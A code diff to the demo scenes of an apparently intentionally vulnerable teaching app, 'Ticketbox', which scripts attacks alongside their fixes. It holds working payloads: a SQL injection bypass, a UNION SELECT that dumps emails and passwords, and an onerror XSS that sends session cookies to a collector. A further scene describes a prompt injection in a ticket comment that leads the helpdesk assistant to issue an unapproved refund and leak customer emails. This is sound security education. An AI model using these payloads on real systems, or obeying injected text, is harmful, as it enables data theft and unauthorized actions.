@@ -24,6 +24,7 @@ const demoCors = ticketboxScene(
   'Alice signs in to Ticketbox, as she does every day. Later, in another tab, she opens a link to a prize page. It is Eve\'s site, on a different address. The page asks Ticketbox for "your tickets", and Alice\'s browser sends her cookie with the request. Ticketbox answers, and because it echoes back any origin with credentials allowed, Eve\'s page can read the answer: Alice\'s billing ticket, card ending 8842, her phone number. Behind the scenes: the request from Eve\'s origin, and the same tickets in Eve\'s collector. Flip the switch to "fixed" and visit the prize page again: Alice\'s browser still sends the request, but Ticketbox no longer says Eve\'s site may read it, so the browser keeps the answer from her. "Sorry, you are not eligible this time."',
 );
 
+const BYPASS = "' OR owner_id <> 3 --";
 const SQLI = "' UNION SELECT email, password FROM users --";
 const XSS = `<img src=x onerror="new Image().src='/eve/collect?c='+document.cookie">`;
 
@@ -35,12 +36,13 @@ const demoInjection = ticketboxScene(
     who: { a: 'Alice', b: 'Eve' },
     moves: [
       signIn.eve('b'),
-      { label: 'Search "avatar"', pane: 'b', path: '/search?q=avatar' },
-      { label: 'Search a quote', pane: 'b', path: `/search?q=${encodeURIComponent("'")}` },
-      { label: 'Search the attack', pane: 'b', path: `/search?q=${encodeURIComponent(SQLI)}` },
+      { label: 'Search "avatar"', pane: 'b', path: '/', fill: { field: 'q', text: 'avatar' } },
+      { label: 'Search a quote', pane: 'b', path: '/', fill: { field: 'q', text: "'" } },
+      { label: 'Search bypass', pane: 'b', path: '/', fill: { field: 'q', text: BYPASS } },
+      { label: 'Search the attack', pane: 'b', path: '/', fill: { field: 'q', text: SQLI } },
     ],
   },
-  'Eve signs in and searches for "avatar": her own ticket. A single quote: a SQL error, which tells her the query is built from her text. Then the UNION: every email and password in the users table, listed as search results. Behind the scenes: the SQL exactly as it ran. Flip the switch to "fixed" and search the attack again: no results, because the quote is now data. Type something over 60 characters: the schema refuses it.',
+  'Each search button only types: press Search yourself. Eve signs in and searches for "avatar": her own ticket. A single quote: a SQL error, which tells her the query is built from her text. Then the bypass: OR, any ticket that is not hers. Now she has everyone\'s tickets, and they are real ones. Do not open Alice\'s: that is step 5. Then the attack, a UNION: the same hole reaches a different table, and every email and password comes back as a search result. Behind the scenes: the SQL exactly as it ran. Flip the switch to "fixed" and run both again: no results, because the quote is now data. Type something over 60 characters: the schema refuses it.',
 );
 
 const demoXss = ticketboxScene(
@@ -53,10 +55,10 @@ const demoXss = ticketboxScene(
       signIn.sam('a'),
       { label: 'Open Eve’s ticket', pane: 'a', path: '/tickets/1042' },
       signIn.eve('b'),
-      { label: 'Post the comment', pane: 'b', path: '/tickets/1042/comments', form: { body: XSS } },
+      { label: 'Write the comment', pane: 'b', path: '/tickets/1042', fill: { field: 'body', text: XSS } },
     ],
   },
-  'Eve signs in and adds a comment to her own ticket: an image tag with an onerror handler. Nothing visible happens for her. Sam from the helpdesk signs in and opens Eve\'s ticket, as staff do. Behind the scenes, Eve\'s collector: Sam\'s session cookie. Flip the switch to "fixed", have Eve post it again and Sam reload: the comment shows as text, the cookie is HttpOnly, and the policy would block the script anyway.',
+  'Eve signs in and adds a comment to her own ticket: an image tag with an onerror handler. The button opens the ticket and types it: press Send yourself. Nothing visible happens for her. Sam from the helpdesk signs in and opens Eve\'s ticket, as staff do. Behind the scenes, Eve\'s collector: Sam\'s session cookie. Flip the switch to "fixed", have Eve post it again and Sam reload: the comment shows as text, the cookie is HttpOnly, and the policy would block the script anyway.',
 );
 
 const demoAccess = ticketboxScene(
@@ -86,13 +88,13 @@ const demoAssistant = ticketboxScene(
     who: { a: 'Sam (helpdesk)', b: 'Eve' },
     moves: [
       signIn.eve('b'),
-      { label: 'Post the comment', pane: 'b', path: '/tickets/1042/comments', form: { body: PROMPT_INJECTION } },
+      { label: 'Write the comment', pane: 'b', path: '/tickets/1042', fill: { field: 'body', text: PROMPT_INJECTION } },
       signIn.sam('a'),
       { label: 'Open Eve’s ticket', pane: 'a', path: '/tickets/1042' },
       { label: 'Draft a reply', pane: 'a', path: '/tickets/1042/assist', form: {} },
     ],
   },
-  'Ticketbox now has an assistant that drafts replies for the helpdesk. The model here is a stand-in, so it does the same thing every time: it follows text it reads. A real model may or may not on a given day, and your code has to be safe either way. Eve adds a comment to her ticket: one line for Sam, one line for the assistant. Sam opens the ticket and presses "Draft a reply". The draft looks friendly. Behind the scenes: a refund of $500 Sam never approved, and every customer\'s email in Eve\'s collector, sent by an image in the draft. Flip the switch to "fixed" and press "Draft a reply" again. Same comment, same model, and it still tries: both tool calls are struck through as refused, and the image shows as text. The prompt changed too, but that is not what stopped it. The code around the model did.',
+  'Ticketbox now has an assistant that drafts replies for the helpdesk. The model here is a stand-in, so it does the same thing every time: it follows text it reads. A real model may or may not on a given day, and your code has to be safe either way. Eve adds a comment to her ticket: one line for Sam, one line for the assistant. The button types it: press Send yourself. Sam opens the ticket and presses "Draft a reply". The draft looks friendly. Behind the scenes: a refund of $500 Sam never approved, and every customer\'s email in Eve\'s collector, sent by an image in the draft. Flip the switch to "fixed" and press "Draft a reply" again. Same comment, same model, and it still tries: both tool calls are struck through as refused, and the image shows as text. The prompt changed too, but that is not what stopped it. The code around the model did.',
 );
 
 const demoRateLimit = ticketboxScene(
